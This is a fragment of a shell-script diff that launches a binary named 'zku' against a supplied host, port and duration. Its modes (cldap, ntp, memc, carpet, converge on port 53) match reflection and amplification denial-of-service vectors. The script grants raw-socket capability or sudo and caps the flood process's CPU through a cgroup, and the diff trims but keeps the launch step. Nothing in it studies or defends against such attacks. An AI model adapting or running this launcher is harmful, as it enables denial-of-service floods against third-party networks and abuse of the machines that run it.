-            cldap)  A="cldap $HOST $PORT $DUR $SIZE" ;;
-            ntp)    A="ntp $HOST $PORT $DUR $SIZE" ;;
-            memc)   A="memc $HOST $PORT $DUR $SIZE" ;;
-            carpet) A="carpet $HOST $PORT $DUR $SIZE" ;;
-            converge)        A="converge auto 53 $DUR" ;;
-            converge-carpet) A="converge-carpet auto 53 $DUR" ;;
             *) echo "bad mode: $MODE" >&2; exit 1 ;;
           esac
 
-          NP="$(nproc)"
-          QT=$(( 45 * NP * 1000 ))
-          USE_CG=0
-          if [ -f /sys/fs/cgroup/cgroup.controllers ] && sudo mkdir -p /sys/fs/cgroup/zku 2>/dev/null; then
-            echo +cpu | sudo tee /sys/fs/cgroup/cgroup.subtree_control >/dev/null 2>&1 || true
-            if [ -f /sys/fs/cgroup/zku/cpu.max ]; then
-              echo "${QT} 100000" | sudo tee /sys/fs/cgroup/zku/cpu.max >/dev/null
-              USE_CG=1
-            fi
-          fi
-
-          if sudo setcap cap_net_raw+ep ./zku 2>/dev/null; then
-            ./zku $A &
-            PID=$!
-          else
-            sudo ./zku $A &
-            PID=$!
-          fi
+          $SUDO ./zku $A &
+          PID=$!
           if [ "$USE_CG" = "1" ]; then
             echo "$PID" | sudo tee /sys/fs/cgroup/zku/cgroup.procs >/dev/null 2>&1 || true
           fi
